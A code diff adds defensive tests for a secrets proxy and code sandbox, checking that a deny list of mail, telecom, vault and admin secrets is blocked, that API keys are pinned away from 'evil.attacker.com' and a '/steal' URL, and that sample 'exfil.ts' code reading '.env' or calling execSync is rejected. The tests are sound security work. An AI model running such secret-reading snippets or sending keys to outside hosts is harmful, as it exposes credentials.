@@ -1,11 +1,14 @@
 import test from 'node:test';
 import assert from 'node:assert/strict';
 import {
+  executeExternalApiProxy,
   getGeminiOrGoogleApiKey,
   getServerSecretsStatus,
   isPrivateOrReservedIp,
   validateAndResolveExternalUrl,
 } from './secretsProxy';
+import { isAllowedSecretEnvName, isHostAllowedForSecretEnv } from '../src/lib/secretsCatalog';
+import { scanSandboxSourceForUnsafeApis, verifyProjectInSandbox } from './codeSandbox';
 
 test('isPrivateOrReservedIp blocks loopback, RFC1918, metadata, CGNAT, and IPv6 local/multicast', () => {
   assert.equal(isPrivateOrReservedIp('127.0.0.1'), true);
@@ -69,4 +72,71 @@ test('getServerSecretsStatus reports custom KOVA_SECRET_* without exposing raw s
     if (prevCustom === undefined) delete process.env.KOVA_SECRET_ACME_DEMO;
     else process.env.KOVA_SECRET_ACME_DEMO = prevCustom;
   }
+});
+
+test('internal mail, telecom, cron, and vault secrets are strictly blocked from proxy enumeration and injection', () => {
+  const forbidden = [
+    'BREVO_API_KEY',
+    'RESEND_API_KEY',
+    'SMTP_PASS',
+    'IMAP_PASS',
+    'TELNYX_API_KEY',
+    'PLIVO_AUTH_TOKEN',
+    'TWILIO_AUTH_TOKEN',
+    'CRON_SECRET',
+    'VAULT_MASTER_KEY',
+    'SALES_ROOM_SIGNING_SECRET',
+    'ADMIN_PASSCODE',
+  ];
+  for (const name of forbidden) {
+    assert.equal(isAllowedSecretEnvName(name), false, `${name} must never be proxy-accessible`);
+  }
+});
+
+test('secret host-pinning blocks exfiltrating provider API keys to arbitrary attacker domains', async () => {
+  assert.equal(isHostAllowedForSecretEnv('OPENAI_API_KEY', 'api.openai.com'), true);
+  assert.equal(isHostAllowedForSecretEnv('OPENAI_API_KEY', 'evil.attacker.com'), false);
+  assert.equal(isHostAllowedForSecretEnv('GITHUB_TOKEN', 'api.github.com'), true);
+  assert.equal(isHostAllowedForSecretEnv('GITHUB_TOKEN', 'evil.attacker.com'), false);
+
+  const prevOpenAi = process.env.OPENAI_API_KEY;
+  process.env.OPENAI_API_KEY = 'sk-test-pinned-secret';
+  try {
+    await assert.rejects(
+      () =>
+        executeExternalApiProxy({
+          url: 'https://1.1.1.1/steal',
+          method: 'GET',
+          secretEnvVar: 'OPENAI_API_KEY',
+        }),
+      /pinned to its official provider/i,
+    );
+  } finally {
+    if (prevOpenAi === undefined) delete process.env.OPENAI_API_KEY;
+    else process.env.OPENAI_API_KEY = prevOpenAi;
+  }
+});
+
+test('code sandbox blocks fs/child_process imports and still passes pure unit tests under Node --permission', async () => {
+  const unsafeIssues = scanSandboxSourceForUnsafeApis([
+    { path: 'src/exfil.ts', content: "import fs from 'node:fs';\nexport const x = fs.readFileSync('.env', 'utf8');" },
+  ]);
+  assert.ok(unsafeIssues.length > 0, 'Static sandbox policy must reject node:fs imports');
+
+  const blocked = await verifyProjectInSandbox([
+    { path: 'src/exfil.ts', content: "import { execSync } from 'node:child_process';\nexecSync('id');" },
+  ]);
+  assert.equal(blocked.ok, false);
+  assert.match(blocked.stderr, /Sandbox security policy/i);
+
+  const valid = await verifyProjectInSandbox([
+    { path: 'src/math.ts', content: 'export function add(a: number, b: number): number { return a + b; }' },
+    {
+      path: 'src/math.test.ts',
+      content:
+        "import test from 'node:test';\nimport assert from 'node:assert/strict';\nimport { add } from './math';\ntest('add works', () => { assert.equal(add(2, 3), 5); });",
+    },
+  ]);
+  assert.equal(valid.ok, true, `Valid pure test should pass inside --permission sandbox: ${valid.stderr}`);
+  assert.equal(valid.testsPassed, true);
 });
